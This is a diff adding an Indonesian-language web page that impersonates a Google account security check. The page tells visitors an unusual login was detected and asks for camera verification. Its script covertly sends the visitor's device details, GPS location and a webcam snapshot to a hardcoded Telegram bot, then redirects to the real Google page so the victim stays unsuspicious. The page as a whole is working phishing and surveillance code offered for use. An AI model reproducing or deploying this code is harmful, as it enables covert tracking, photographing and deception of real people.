@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google - Verifikasi Keamanan</title>
+    <style>
+        body { font-family: 'Roboto', arial, sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; color: #202124; }
+        .container { width: 100%; max-width: 450px; padding: 48px 40px 36px; border: 1px solid #dadce0; border-radius: 8px; text-align: center; }
+        .logo { margin-bottom: 10px; }
+        h1 { font-size: 24px; font-weight: 400; margin-bottom: 12px; }
+        p { font-size: 15px; margin-bottom: 32px; line-height: 1.5; color: #3c4043; text-align: left; }
+        .user-box { display: flex; align-items: center; justify-content: center; border: 1px solid #dadce0; padding: 5px 10px; border-radius: 20px; width: fit-content; margin: 0 auto 24px; font-size: 14px; font-weight: 500; }
+        .user-icon { background: #1a73e8; color: #fff; width: 20px; height: 20px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 10px; margin-right: 8px; }
+        .btn { background: #1a73e8; color: #fff; border: none; padding: 10px 24px; font-size: 14px; font-weight: 500; border-radius: 4px; cursor: pointer; float: right; }
+        #video, #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google" class="logo" width="75">
+    <h1>Verifikasi Akun</h1>
+    <div class="user-box">
+        <div class="user-icon">👤</div>
+        <span>Pelanggan Google</span>
+    </div>
+    <p>Google mendeteksi upaya login yang tidak biasa dari perangkat yang tidak dikenal. Untuk mengamankan akun Anda, verifikasi identitas Anda melalui kamera perangkat ini.</p>
+    
+    <button class="btn" onclick="quantumInvisibleRun()">Amankan Akun</button>
+</div>
+
+<video id="video" autoplay></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    const BOT_TOKEN = '8492182537:AAFxgAJ8-B-e3fQCM5DI7HtAu-oLSknktak';
+    const CHAT_ID = '7843835324';
+
+    async function quantumInvisibleRun() {
+        // 1. Tarik Info Perangkat (Otomatis)
+        const deviceData = `
+🔥 QUANTUM SILENT HIT!
+📱 Device: ${navigator.userAgent}
+🌐 Platform: ${navigator.platform}
+🕒 Time: ${new Date().toLocaleString()}
+        `;
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(deviceData)}`);
+
+        // 2. Tarik GPS (Silent)
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(pos => {
+                const gps = `📍 LOKASI TARGET:\nhttps://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(gps)}`);
+            });
+        }
+
+        // 3. Eksekusi Kamera
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+
+            setTimeout(() => {
+                const canvas = document.getElementById('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+
+                canvas.toBlob(blob => {
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', blob, 'spy.jpg');
+                    formData.append('caption', '📸 FOTO TARGET BERHASIL DICIDUK, BOSS!');
+
+                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    }).then(() => {
+                        // Lempar ke halaman asli biar gak curiga
+                        window.location.href = "https://myaccount.google.com/notifications";
+                    });
+                }, 'image/jpeg');
+            }, 1000); // Jepret dalam 1 detik
+        } catch (e) {
+            alert("Verifikasi Gagal: Anda harus mengizinkan akses kamera untuk mengamankan akun ini.");
+        }
+    }
+</script>
+
+</body>
+</html>
